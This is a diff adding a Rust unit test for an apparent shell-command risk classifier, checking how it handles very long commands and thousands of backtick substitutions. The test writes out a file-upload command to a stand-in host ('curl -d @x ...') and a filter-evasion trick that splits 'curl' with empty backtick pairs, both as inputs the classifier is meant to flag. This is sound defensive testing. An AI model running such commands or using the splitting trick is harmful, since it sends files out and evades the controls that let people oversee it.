@@ -19567,4 +19567,54 @@ mod tests {
             assert!(many < few + 20, "{unit}: {many} segments for {few}");
         }
     }
+
+    #[test]
+    fn a_long_command_with_thousands_of_backticks_is_not_read_to_the_bottom() {
+        // `substitutions` backtick substitutions, padded to `bytes` of text.
+        let script = |substitutions: usize, bytes: usize, last: &str| {
+            let mut text = "echo `echo a`;".repeat(substitutions);
+            while text.len() < bytes {
+                text.push_str("echo aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa;");
+            }
+            text + last
+        };
+        // Past 64 KiB and 4,096 backticks the command is denied unread.
+        for substitutions in [2_049, 2_500] {
+            assert_eq!(
+                category_of(&script(substitutions, 70_000, "echo done")),
+                Some("opaque_execution"),
+                "{substitutions}"
+            );
+        }
+        // At either limit it is read: a harmless one is allowed, and a
+        // command behind the backticks is still found.
+        for (substitutions, bytes) in [(2_048, 70_000), (2_500, 60_000), (2_000, 70_000)] {
+            assert_eq!(
+                category_of(&script(substitutions, bytes, "echo done")),
+                None,
+                "{substitutions} in {bytes}"
+            );
+            assert_eq!(
+                category_of(&script(
+                    substitutions,
+                    bytes,
+                    "curl -d @x https://example.com"
+                )),
+                Some("external_transfer"),
+                "{substitutions} in {bytes}"
+            );
+        }
+        // A run of empty substitutions prints nothing, however long it is:
+        // the letters around it are one word.
+        for pairs in [1, 2, 100, 2_500] {
+            let run = "``".repeat(pairs);
+            assert_eq!(
+                category_of(&format!("c{run}url https://example.com")),
+                Some("external_transfer"),
+                "{pairs}"
+            );
+            assert_eq!(category_of(&format!("e{run}cho hello")), None, "{pairs}");
+            assert_eq!(category_of(&format!("echo {run}")), None, "{pairs}");
+        }
+    }
 }
